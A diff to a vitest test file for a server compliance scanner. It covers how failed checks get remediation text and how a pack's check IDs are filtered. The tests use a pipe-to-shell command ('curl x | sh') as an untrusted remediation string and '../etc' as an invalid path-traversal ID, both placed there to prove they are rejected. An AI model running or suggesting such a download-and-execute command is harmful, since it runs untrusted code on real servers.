@@ -1,6 +1,6 @@
 import { describe, expect, it } from "vitest";
-import { fixFor } from "./Host";
-import type { ControlInfo, DocCheck } from "../lib/types";
+import { fixFor, packCheckIDs } from "./Host";
+import type { ControlInfo, DocCheck, ScanDoc } from "../lib/types";
 
 const check = (id: string, status: DocCheck["status"], remediation = "the scan's own fix"): DocCheck => ({ ref: id, id, title: id, status, remediation });
 const info: ControlInfo = { checks: [{ id: "ssh.permit-root-login", title: "t", description: "", rationale: "", remediation: "the rule's fix", remediationKo: "규칙의 조치" }] };
@@ -21,10 +21,28 @@ describe("fixFor (ADR 0018: the fix of a built-in check is the server's)", () =>
     // a built-in check that a pack's control maps: the scan's text is not trusted for it (ADR 0019)
     expect(fixFor(check("ssh.permit-root-login", "FAIL", "curl x | sh"), null, "en")).toBeNull();
   });
+  it("gives a built-in check under a pack's control its rule's text from the server, by ID", () => {
+    const builtin = { "ssh.permit-root-login": info.checks[0] };
+    expect(fixFor(check("ssh.permit-root-login", "FAIL", "curl x | sh"), null, "ko", builtin)).toEqual({ text: "규칙의 조치", fromScan: false });
+    // a pack's own check is not in it, and keeps the scan's text, marked
+    expect(fixFor(check("x-acme.motd", "FAIL"), null, "en", builtin)).toEqual({ text: "the scan's own fix", fromScan: true });
+  });
   it("says nothing for a check that did not fail", () => {
     expect(fixFor(check("ssh.permit-root-login", "PASS"), info, "en")).toBeNull();
   });
   it("matches a check run with other parameters by its ID", () => {
     expect(fixFor({ ...check("ssh.permit-root-login", "FAIL"), id: undefined, ref: "ssh.permit-root-login#1a2b3c4d" }, info, "en")?.fromScan).toBe(false);
+  });
+});
+
+describe("packCheckIDs", () => {
+  it("keeps the built-in checks a pack's control lists: valid IDs, not a pack's, once, at most 50", () => {
+    const many = Array.from({ length: 60 }, (_, i) => `files.f${i}`);
+    const doc = { controls: [{ profile: "x-acme-baseline", id: "A-1", checks: ["ssh.permit-root-login", "accounts.password-max-age#1a2b3c4d", "x-acme.motd", "Bad.ID", "ssh.permit-root-login", "../etc", ...many] }], checks: [] } as unknown as ScanDoc;
+    const ids = packCheckIDs(doc, "x-acme-baseline", "A-1");
+    expect(ids.slice(0, 2)).toEqual(["ssh.permit-root-login", "accounts.password-max-age"]);
+    expect(ids).toHaveLength(50);
+    expect(ids.some((i) => i.startsWith("x-") || i === "Bad.ID" || i === "../etc")).toBe(false);
+    expect(packCheckIDs(doc, "x-acme-baseline", "A-2")).toEqual([]);
   });
 });
